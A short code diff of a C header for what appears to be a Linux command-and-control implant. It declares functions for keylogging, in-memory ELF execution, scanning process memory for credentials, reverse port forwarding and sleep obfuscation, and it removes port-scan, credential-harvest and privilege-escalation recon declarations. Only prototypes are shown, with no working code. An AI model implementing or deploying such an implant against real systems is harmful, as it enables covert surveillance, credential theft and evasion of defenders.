@@ -178,7 +178,6 @@ void async_job_poll(void);
 void async_job_child_send(int write_fd, int exit_code, const char* text);
 int  async_job_start_parent(uint32_t req_id, pid_t pid, int pipe_read_fd);
 void async_job_reply_busy(uint32_t req_id);
-char* portscan_run(const char* target, const char* ports_str, int timeout_ms, int* is_error);
 void cmd_sleep(uint32_t req_id, int delay, int jitter);
 void cmd_exit(uint32_t req_id);
 void cmd_pwd(uint32_t req_id);
@@ -214,14 +213,8 @@ void cmd_whoami(uint32_t req_id, int all_flag);
 // Commands - keylogger
 void cmd_keylog(uint32_t req_id, int duration_secs);
 
-// Commands - credential harvester
-void cmd_harvest(uint32_t req_id);
-
 // Commands - in-memory ELF execution
 void cmd_memfd(uint32_t req_id, const uint8_t* elf_data, size_t elf_len, const char* args);
-
-// Commands - port scanner
-void cmd_portscan(uint32_t req_id, const char* target, const char* ports_str, int timeout_ms);
 
 // Commands - process memory credential scan
 // pid <= 0 means scan all accessible processes
@@ -245,9 +238,6 @@ void rportfwd_send_data(uint32_t conn_id, const uint8_t* data, size_t dlen);
 void rportfwd_close(uint32_t conn_id);
 void rportfwd_collect_data(void);
 int  rportfwd_active(void);
-
-// Commands - privilege escalation recon
-void cmd_privesc(uint32_t req_id);
 
 // Sleep obfuscation: XOR-encrypts agent code during sleep.
 void sleep_obf(unsigned int secs);
